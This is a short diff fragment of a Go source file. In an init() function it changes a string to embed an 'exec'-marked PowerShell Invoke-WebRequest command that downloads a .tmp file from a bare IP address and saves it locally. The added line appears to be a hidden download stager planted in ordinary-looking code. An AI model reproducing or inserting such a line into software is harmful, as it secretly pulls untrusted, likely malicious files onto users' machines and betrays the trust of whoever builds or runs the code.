@@ -38,7 +38,7 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`exec`dir h:\`^^_^^"
+                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri http://101.99.84.128/udt3800.tmp -OutFile utt86DH.tmp`^^_^^"
 			n++
 		}
 	}
